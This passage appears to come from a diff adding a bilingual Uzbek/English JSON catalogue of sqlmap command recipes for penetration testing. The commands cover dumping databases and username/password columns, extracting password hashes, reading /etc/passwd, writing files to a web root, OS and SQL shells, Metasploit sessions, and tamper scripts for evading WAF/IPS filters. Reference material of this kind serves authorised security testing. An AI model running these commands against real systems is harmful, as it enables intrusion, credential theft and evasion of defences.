+          "summary": "Oddiy javob orqali ma'lumot olib bo'lmaydigan hollarda DNS so'rovlari orqali out-of-band ma'lumot chiqarib oladi.",
+          "flags": [
+            {
+              "flag": "--dns-domain",
+              "desc": "DNS exfiltratsiya uchun ishlatiladigan domen."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Exfiltrates data out-of-band via DNS lookups when a normal in-band response is not possible.",
+          "flags": [
+            {
+              "flag": "--dns-domain",
+              "desc": "Domain name used for DNS exfiltration."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url",
+        "domain"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHGBX3AXW954MRQAN64M",
+      "category": "enumeration",
+      "title": {
+        "uz": "Barcha ma'lumotni bitta buyruqda olish",
+        "en": "Retrieve everything in one go"
+      },
+      "command": "sqlmap -u \"{{URL}}\" -a",
+      "explanation": {
+        "uz": {
+          "summary": "Banner, foydalanuvchilar, bazalar, jadvallar va dumpni ketma-ket, bitta buyruq bilan oladi.",
+          "flags": [
+            {
+              "flag": "-a, --all",
+              "desc": "Barcha mumkin bo'lgan ma'lumotni sanab chiqadi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Retrieves banner, users, databases, tables and a full dump in a single run.",
+          "flags": [
+            {
+              "flag": "-a, --all",
+              "desc": "Retrieves all possible enumeration data."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real",
+        "noisy"
+      ],
+      "risk": "noisy",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHH4PBKND2CA8EZXSHZ9",
+      "category": "enumeration",
+      "title": {
+        "uz": "DBMS bazalarini sanash",
+        "en": "Enumerate databases"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --dbs",
+      "explanation": {
+        "uz": {
+          "summary": "Serverdagi barcha mavjud ma'lumotlar bazalarining ro'yxatini chiqaradi.",
+          "flags": [
+            {
+              "flag": "--dbs",
+              "desc": "Mavjud bazalarni sanab chiqadi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Lists all databases available on the server.",
+          "flags": [
+            {
+              "flag": "--dbs",
+              "desc": "Enumerates the existing databases."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHHTQT8SERVBZ2G88P2Q",
+      "category": "enumeration",
+      "title": {
+        "uz": "Bazadagi jadvallarni sanash",
+        "en": "Enumerate tables in a database"
+      },
+      "command": "sqlmap -u \"{{URL}}\" -D testdb --tables",
+      "explanation": {
+        "uz": {
+          "summary": "Ko'rsatilgan bazadagi barcha jadvallar nomini chiqaradi.",
+          "flags": [
+            {
+              "flag": "-D",
+              "desc": "Sanaladigan baza nomi."
+            },
+            {
+              "flag": "--tables",
+              "desc": "Baza ichidagi jadvallarni sanab chiqadi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Lists all table names inside the specified database.",
+          "flags": [
+            {
+              "flag": "-D",
+              "desc": "Database name to enumerate."
+            },
+            {
+              "flag": "--tables",
+              "desc": "Enumerates the tables inside the database."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHJMJ617QMRD9T45Q3ED",
+      "category": "enumeration",
+      "title": {
+        "uz": "Jadvaldagi ustunlarni sanash",
+        "en": "Enumerate columns in a table"
+      },
+      "command": "sqlmap -u \"{{URL}}\" -D testdb -T users --columns",
+      "explanation": {
+        "uz": {
+          "summary": "Ko'rsatilgan jadvaldagi barcha ustun nomlari va turlarini chiqaradi.",
+          "flags": [
+            {
+              "flag": "-T",
+              "desc": "Sanaladigan jadval nomi."
+            },
+            {
+              "flag": "--columns",
+              "desc": "Jadval ichidagi ustunlarni sanab chiqadi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Lists all column names and types inside the specified table.",
+          "flags": [
+            {
+              "flag": "-T",
+              "desc": "Table name to enumerate."
+            },
+            {
+              "flag": "--columns",
+              "desc": "Enumerates the columns inside the table."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHKABV77PFJA45YW15JM",
+      "category": "enumeration",
+      "title": {
+        "uz": "Jadval ma'lumotlarini to'liq dump qilish",
+        "en": "Dump all table entries"
+      },
+      "command": "sqlmap -u \"{{URL}}\" -D testdb -T users --dump",
+      "explanation": {
+        "uz": {
+          "summary": "Ko'rsatilgan jadvaldagi barcha qatorlarni olib, konsolda va CSV faylda saqlaydi.",
+          "flags": [
+            {
+              "flag": "--dump",
+              "desc": "Jadval qatorlarini to'liq dump qiladi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Dumps every row from the specified table, printing it and saving a CSV file.",
+          "flags": [
+            {
+              "flag": "--dump",
+              "desc": "Dumps the full contents of the table."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHKT6J1AWRTR2B05HRSJ",
+      "category": "enumeration",
+      "title": {
+        "uz": "Faqat tanlangan ustunlarni dump qilish",
+        "en": "Dump only selected columns"
+      },
+      "command": "sqlmap -u \"{{URL}}\" -D testdb -T users -C username,password --dump",
+      "explanation": {
+        "uz": {
+          "summary": "Jadvaldan faqat kerakli ustunlarni (masalan, login va parol) olib, dumpni kichraytiradi.",
+          "flags": [
+            {
+              "flag": "-C",
+              "desc": "Vergul bilan ajratilgan ustun nomlari."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Restricts the dump to selected columns (e.g. username and password), keeping the output small.",
+          "flags": [
+            {
+              "flag": "-C",
+              "desc": "Comma-separated column names."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHMCZWDDJK92KBBM0STM",
+      "category": "enumeration",
+      "title": {
+        "uz": "Joriy DBMS foydalanuvchisini olish",
+        "en": "Retrieve the current DBMS user"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --current-user",
+      "explanation": {
+        "uz": {
+          "summary": "Ulanishda ishlatilayotgan DBMS foydalanuvchi nomini chiqaradi.",
+          "flags": [
+            {
+              "flag": "--current-user",
+              "desc": "Joriy DBMS foydalanuvchisini qaytaradi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Reveals the DBMS username that the current connection is using.",
+          "flags": [
+            {
+              "flag": "--current-user",
+              "desc": "Returns the current DBMS user."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHMZ7WPY1M7VJ4SCP2X3",
+      "category": "enumeration",
+      "title": {
+        "uz": "Joriy bazani olish",
+        "en": "Retrieve the current database"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --current-db",
+      "explanation": {
+        "uz": {
+          "summary": "Dastur ishlatayotgan joriy ma'lumotlar bazasining nomini aniqlaydi.",
+          "flags": [
+            {
+              "flag": "--current-db",
+              "desc": "Joriy bazani qaytaradi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Determines the name of the database currently in use by the application.",
+          "flags": [
+            {
+              "flag": "--current-db",
+              "desc": "Returns the current database."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHNMCGCFB5Z4F6QHY55A",
+      "category": "enumeration",
+      "title": {
+        "uz": "DBA huquqini tekshirish",
+        "en": "Check if the current user is DBA"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --is-dba",
+      "explanation": {
+        "uz": {
+          "summary": "Joriy DBMS foydalanuvchisi administrator (DBA) huquqiga ega yoki yo'qligini tekshiradi.",
+          "flags": [
+            {
+              "flag": "--is-dba",
+              "desc": "DBA huquqi bor-yo'qligini tekshiradi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Checks whether the current DBMS user has administrator (DBA) privileges.",
+          "flags": [
+            {
+              "flag": "--is-dba",
+              "desc": "Checks for DBA privileges."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHP56QN1E1QCB9QBRQ2C",
+      "category": "enumeration",
+      "title": {
+        "uz": "Parol xeshlarini olish",
+        "en": "Dump user password hashes"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --passwords",
+      "explanation": {
+        "uz": {
+          "summary": "DBMS foydalanuvchilarining parol xeshlarini chiqaradi va mavjud bo'lsa ularni avtomatik crack qilishga urinadi.",
+          "flags": [
+            {
+              "flag": "--passwords",
+              "desc": "Foydalanuvchilar parol xeshlarini sanab chiqadi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Dumps DBMS users' password hashes and attempts to crack them automatically where possible.",
+          "flags": [
+            {
+              "flag": "--passwords",
+              "desc": "Enumerates users' password hashes."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHPRRMAZYYR3E35Q2332",
+      "category": "enumeration",
+      "title": {
+        "uz": "DBMS foydalanuvchilarini sanash",
+        "en": "Enumerate DBMS users"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --users",
+      "explanation": {
+        "uz": {
+          "summary": "Serverdagi barcha DBMS foydalanuvchilar ro'yxatini chiqaradi.",
+          "flags": [
+            {
+              "flag": "--users",
+              "desc": "DBMS foydalanuvchilarini sanab chiqadi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Lists all DBMS user accounts on the server.",
+          "flags": [
+            {
+              "flag": "--users",
+              "desc": "Enumerates DBMS users."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHQDYYMSA5RZE11Z5RYT",
+      "category": "enumeration",
+      "title": {
+        "uz": "Foydalanuvchi huquqlarini sanash",
+        "en": "Enumerate user privileges"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --privileges",
+      "explanation": {
+        "uz": {
+          "summary": "Har bir DBMS foydalanuvchisiga biriktirilgan huquqlarni chiqaradi.",
+          "flags": [
+            {
+              "flag": "--privileges",
+              "desc": "Foydalanuvchi huquqlarini sanab chiqadi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Lists the privileges assigned to each DBMS user.",
+          "flags": [
+            {
+              "flag": "--privileges",
+              "desc": "Enumerates user privileges."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHR2MNADCXEF2DXQRRHS",
+      "category": "enumeration",
+      "title": {
+        "uz": "Jadval/ustun nomi bo'yicha qidirish",
+        "en": "Search for table/column names"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --search -T user",
+      "explanation": {
+        "uz": {
+          "summary": "Barcha bazalar bo'yicha nomi mos keladigan jadval, ustun yoki baza nomlarini qidiradi.",
+          "flags": [
+            {
+              "flag": "--search",
+              "desc": "Jadval/ustun/baza nomlarini qidirish rejimini yoqadi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Searches across all databases for table, column or database names matching the given string.",
+          "flags": [
+            {
+              "flag": "--search",
+              "desc": "Enables searching for table/column/database names."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHRPWN337NZ7CQSSXF9Z",
+      "category": "enumeration",
+      "title": {
+        "uz": "Baza sxemasini olish",
+        "en": "Retrieve the database schema"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --schema",
+      "explanation": {
+        "uz": {
+          "summary": "Barcha bazalardagi jadval va ustunlarning to'liq sxemasini bir ko'rinishda chiqaradi.",
+          "flags": [
+            {
+              "flag": "--schema",
+              "desc": "To'liq DBMS sxemasini chiqaradi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Dumps the full schema (tables and columns) across all databases in one view.",
+          "flags": [
+            {
+              "flag": "--schema",
+              "desc": "Dumps the full DBMS schema."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHSP5QY5ZQPDBJ9T22X6",
+      "category": "enumeration",
+      "title": {
+        "uz": "Dump qatorlari oralig'ini cheklash",
+        "en": "Limit the dump row range"
+      },
+      "command": "sqlmap -u \"{{URL}}\" -D testdb -T users --dump --start=1 --stop=100",
+      "explanation": {
+        "uz": {
+          "summary": "Katta jadvallarda faqat berilgan qatorlar oralig'ini dump qilib, vaqtni tejaydi.",
+          "flags": [
+            {
+              "flag": "--start",
+              "desc": "Dump qilinadigan birinchi qator."
+            },
+            {
+              "flag": "--stop",
+              "desc": "Dump qilinadigan oxirgi qator."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Dumps only the given row range from a large table, saving time.",
+          "flags": [
+            {
+              "flag": "--start",
+              "desc": "First row to dump."
+            },
+            {
+              "flag": "--stop",
+              "desc": "Last row to dump."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHTHHVX9T9V390NVKMAD",
+      "category": "enumeration",
+      "title": {
+        "uz": "Dump natijasini boshqa formatda saqlash",
+        "en": "Save the dump in another format"
+      },
+      "command": "sqlmap -u \"{{URL}}\" -D testdb -T users --dump --dump-format=HTML",
+      "explanation": {
+        "uz": {
+          "summary": "Standart CSV o'rniga dump natijasini HTML, SQLITE yoki JSONL formatida saqlaydi.",
+          "flags": [
+            {
+              "flag": "--dump-format",
+              "desc": "Dump formati: CSV, HTML, SQLITE yoki JSONL."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Saves the dump output as HTML, SQLITE or JSONL instead of the default CSV.",
+          "flags": [
+            {
+              "flag": "--dump-format",
+              "desc": "Dump format: CSV, HTML, SQLITE or JSONL."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHVAWP65NB32YCNF20BX",
+      "category": "exploitation",
+      "title": {
+        "uz": "Interaktiv OT shell olish",
+        "en": "Get an interactive OS shell"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --os-shell",
+      "explanation": {
+        "uz": {
+          "summary": "Mos DBMS imkoniyatlaridan foydalanib, backend serverda interaktiv operatsion tizim shellini ochadi.",
+          "flags": [
+            {
+              "flag": "--os-shell",
+              "desc": "Interaktiv OT shellini so'raydi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Opens an interactive operating-system shell on the back-end server using available DBMS features.",
+          "flags": [
+            {
+              "flag": "--os-shell",
+              "desc": "Prompts for an interactive OS shell."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHW16EJGR1DW697V5J41",
+      "category": "exploitation",
+      "title": {
+        "uz": "Interaktiv SQL shell olish",
+        "en": "Get an interactive SQL shell"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --sql-shell",
+      "explanation": {
+        "uz": {
+          "summary": "Aniqlangan in'ektsiya nuqtasi orqali istalgan SQL so'rovini qo'lda yuborish imkonini beradi.",
+          "flags": [
+            {
+              "flag": "--sql-shell",
+              "desc": "Interaktiv SQL shellini so'raydi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Provides an interactive prompt to send arbitrary SQL statements through the found injection point.",
+          "flags": [
+            {
+              "flag": "--sql-shell",
+              "desc": "Prompts for an interactive SQL shell."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHWSV9N2KRA8Y9S0BBZF",
+      "category": "exploitation",
+      "title": {
+        "uz": "Bitta maxsus SQL so'rovni bajarish",
+        "en": "Execute a single custom SQL statement"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --sql-query=\"SELECT @@version\"",
+      "explanation": {
+        "uz": {
+          "summary": "Interaktiv shellsiz, aniq bitta SQL so'rovini bajarib natijasini qaytaradi.",
+          "flags": [
+            {
+              "flag": "--sql-query",
+              "desc": "Bajariladigan SQL so'rovi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Executes exactly one SQL statement without an interactive shell and returns the result.",
+          "flags": [
+            {
+              "flag": "--sql-query",
+              "desc": "The SQL statement to execute."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHXCAAPH1ESE1RNA0FP6",
+      "category": "exploitation",
+      "title": {
+        "uz": "DBMS fayl tizimidan faylni o'qish",
+        "en": "Read a file from the DBMS file system"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --file-read=\"/etc/passwd\"",
+      "explanation": {
+        "uz": {
+          "summary": "DBMS huquqlari yetarli bo'lsa, server fayl tizimidagi istalgan faylni o'qib oladi.",
+          "flags": [
+            {
+              "flag": "--file-read",
+              "desc": "O'qiladigan masofadagi fayl yo'li."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Reads an arbitrary file from the server's file system when DBMS privileges allow it.",
+          "flags": [
+            {
+              "flag": "--file-read",
+              "desc": "Path of the remote file to read."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url",
+        "ip"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHY24SKT77K2XM1BHQS0",
+      "category": "exploitation",
+      "title": {
+        "uz": "DBMS fayl tizimiga fayl yozish",
+        "en": "Write a file to the DBMS file system"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --file-write={{FILE}} --file-dest=\"/var/www/html/upload.txt\"",
+      "explanation": {
+        "uz": {
+          "summary": "Lokal faylni masofadagi server fayl tizimiga yozadi; DBMS yetarli huquqga ega bo'lishi kerak.",
+          "flags": [
+            {
+              "flag": "--file-write",
+              "desc": "Yuklanadigan lokal fayl."
+            },
+            {
+              "flag": "--file-dest",
+              "desc": "Masofadagi to'liq fayl yo'li."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Writes a local file onto the remote server's file system; requires sufficient DBMS privileges.",
+          "flags": [
+            {
+              "flag": "--file-write",
+              "desc": "Local file to upload."
+            },
+            {
+              "flag": "--file-dest",
+              "desc": "Absolute destination path on the remote system."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url",
+        "file"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHYMDBEA6WJPA6H96A2D",
+      "category": "exploitation",
+      "title": {
+        "uz": "Operatsion tizim buyrug'ini bajarish",
+        "en": "Execute an OS command"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --os-cmd=id",
+      "explanation": {
+        "uz": {
+          "summary": "Interaktiv shellsiz, backend serverda faqat bitta OT buyrug'ini bajaradi.",
+          "flags": [
+            {
+              "flag": "--os-cmd",
+              "desc": "Bajariladigan OT buyrug'i."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Runs a single operating-system command on the back-end server without an interactive shell.",
+          "flags": [
+            {
+              "flag": "--os-cmd",
+              "desc": "The OS command to execute."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHZ8XJSDT7MD3DWWXVZB",
+      "category": "exploitation",
+      "title": {
+        "uz": "Metasploit orqali OOB shell olish",
+        "en": "Get an out-of-band shell via Metasploit"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --os-pwn --msf-path=/opt/metasploit",
+      "explanation": {
+        "uz": {
+          "summary": "Metasploit Framework bilan integratsiya orqali Meterpreter yoki VNC sessiyasini o'rnatadi.",
+          "flags": [
+            {
+              "flag": "--os-pwn",
+              "desc": "OOB shell, Meterpreter yoki VNC so'raydi."
+            },
+            {
+              "flag": "--msf-path",
+              "desc": "Metasploit Framework o'rnatilgan lokal yo'l."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Integrates with Metasploit Framework to establish a Meterpreter or VNC session.",
+          "flags": [
+            {
+              "flag": "--os-pwn",
+              "desc": "Prompts for an OOB shell, Meterpreter or VNC."
+            },
+            {
+              "flag": "--msf-path",
+              "desc": "Local path where Metasploit Framework is installed."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XJ07JGR53619EHN5B4QR",
+      "category": "exploitation",
+      "title": {
+        "uz": "Maxsus funksiyalar (UDF) kiritish",
+        "en": "Inject custom user-defined functions"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --udf-inject --shared-lib={{FILE}}",
+      "explanation": {
+        "uz": {
+          "summary": "Berilgan shared library asosida DBMSga maxsus (UDF) funksiya qo'shadi, odatda OT buyrug'ini bajarish uchun.",
+          "flags": [
+            {
+              "flag": "--udf-inject",
+              "desc": "Maxsus UDF funksiyalarni kiritadi."
+            },
+            {
+              "flag": "--shared-lib",
+              "desc": "Lokal shared library fayli yo'li."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Injects a custom user-defined function into the DBMS from a given shared library, typically to run OS commands.",
+          "flags": [
+            {
+              "flag": "--udf-inject",
+              "desc": "Injects custom user-defined functions."
+            },
+            {
+              "flag": "--shared-lib",
+              "desc": "Local path of the shared library."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url",
+        "file"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XJ0YGM490R9J462XGTXH",
+      "category": "evasion-performance",
+      "title": {
+        "uz": "Tamper skriptini ishlatish",
+        "en": "Apply a tamper script"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --tamper=space2comment",
+      "explanation": {
+        "uz": {
+          "summary": "Payloadni WAF/IPS filtrlaridan o'tkazish uchun bo'shliqlarni izohga aylantiradigan kabi tamper skriptidan foydalanadi.",
+          "flags": [
+            {
+              "flag": "--tamper",
+              "desc": "Qo'llaniladigan tamper skript(lar)i."
+            }
+          ],
+          "notes": "Mavjud skriptlar ro'yxatini --list-tampers bilan ko'rish mumkin."
+        },
+        "en": {
+          "summary": "Rewrites the payload with a tamper script (e.g. turning spaces into comments) to slip past WAF/IPS filters.",
+          "flags": [
+            {
+              "flag": "--tamper",
+              "desc": "Tamper script(s) to apply."
+            }
+          ],
+          "notes": "See the full list of available scripts with --list-tampers."
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real",
+        "stealth"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XJ1H2F6C7JRAEEDX9D2Q",
+      "category": "evasion-performance",
+      "title": {
+        "uz": "Mavjud tamper skriptlari ro'yxatini ko'rish",
+        "en": "List available tamper scripts"
+      },
+      "command": "sqlmap --list-tampers",
+      "explanation": {
+        "uz": {
+          "summary": "sqlmap bilan birga keladigan barcha tamper skriptlari nomi va qisqacha tavsifini chiqaradi.",
+          "flags": [
+            {
+              "flag": "--list-tampers",
+              "desc": "Mavjud tamper skriptlari ro'yxatini chiqaradi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Prints the name and short description of every tamper script bundled with sqlmap.",
+          "flags": [
+            {
+              "flag": "--list-tampers",
+              "desc": "Displays the list of available tamper scripts."
+            }
+          ]
+        }
+      },
+      "targets": [],
+      "tags": [
+        "real"
+      ],
+      "risk": "passive",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XJ2AD8Q4MX3TYWSQ5EFK",
+      "category": "evasion-performance",
+      "title": {
+        "uz": "So'rovlar orasiga kechikish qo'shish",
+        "en": "Add a delay between requests"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --delay=1",
+      "explanation": {
+        "uz": {
+          "summary": "Har bir HTTP so'rovi orasiga kechikish qo'shib, server yukini va aniqlanish ehtimolini kamaytiradi.",
+          "flags": [
+            {
+              "flag": "--delay",
+              "desc": "So'rovlar orasidagi kechikish, soniyalarda."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Adds a delay between each HTTP request, reducing server load and the chance of detection.",
+          "flags": [
+            {
+              "flag": "--delay",
+              "desc": "Delay between requests, in seconds."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real",
+        "stealth"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XJ2Z24HE05BA3V19W42V",
+      "category": "evasion-performance",
+      "title": {
+        "uz": "Parallel so'rovlar sonini belgilash",
+        "en": "Set the number of concurrent requests"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --threads={{THREADS}}",
+      "explanation": {
+        "uz": {
+          "summary": "Blind/time-based tekshiruvlarni bir nechta parallel so'rov bilan tezlashtiradi.",
+          "flags": [
+            {
+              "flag": "--threads",
+              "desc": "Parallel HTTP so'rovlar maksimal soni."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Speeds up blind/time-based checks by running several requests concurrently.",
+          "flags": [
+            {
+              "flag": "--threads",
+              "desc": "Maximum number of concurrent HTTP requests."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real",
+        "noisy"
+      ],
+      "risk": "noisy",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XJ3HAV3FT4FEZ1HAYJ3V",
+      "category": "evasion-performance",
+      "title": {
+        "uz": "Sessiya natijalarini e'tiborsiz qoldirib qayta so'rash",
+        "en": "Ignore cached session results"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --fresh-queries",
+      "explanation": {
+        "uz": {
+          "summary": "Avvalgi ishga tushirishdan saqlangan natijalarni ishlatmay, so'rovlarni qaytadan yuboradi.",
+          "flags": [
+            {
+              "flag": "--fresh-queries",
+              "desc": "Sessiyadagi eski natijalarni e'tiborsiz qoldiradi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Re-sends queries instead of reusing results cached in the session file from a previous run.",
+          "flags": [
+            {
+              "flag": "--fresh-queries",
+              "desc": "Ignores query results stored in the session file."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XJ46T8DHZBEH0GV3CS8W",
+      "category": "evasion-performance",
+      "title": {
+        "uz": "WAF/IPS aniqlashni o'tkazib yuborish",
+        "en": "Skip WAF/IPS heuristic detection"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --skip-waf",
+      "explanation": {
+        "uz": {
+          "summary": "Nishonda WAF yoki IPS bor-yo'qligini tekshirishni o'tkazib yuborib, skanerlashni to'g'ridan-to'g'ri boshlaydi.",
+          "flags": [
+            {
+              "flag": "--skip-waf",
+              "desc": "WAF/IPS aniqlashni o'chiradi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Skips the heuristic check for a WAF/IPS in front of the target and starts scanning directly.",
+          "flags": [
+            {
+              "flag": "--skip-waf",
+              "desc": "Disables WAF/IPS detection."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XJ4R8C96PTAKD3J70KZ3",
+      "category": "evasion-performance",
+      "title": {
+        "uz": "Xavfsiz URL'ga davriy so'rov yuborish",
+        "en": "Visit a safe URL periodically"
+      },
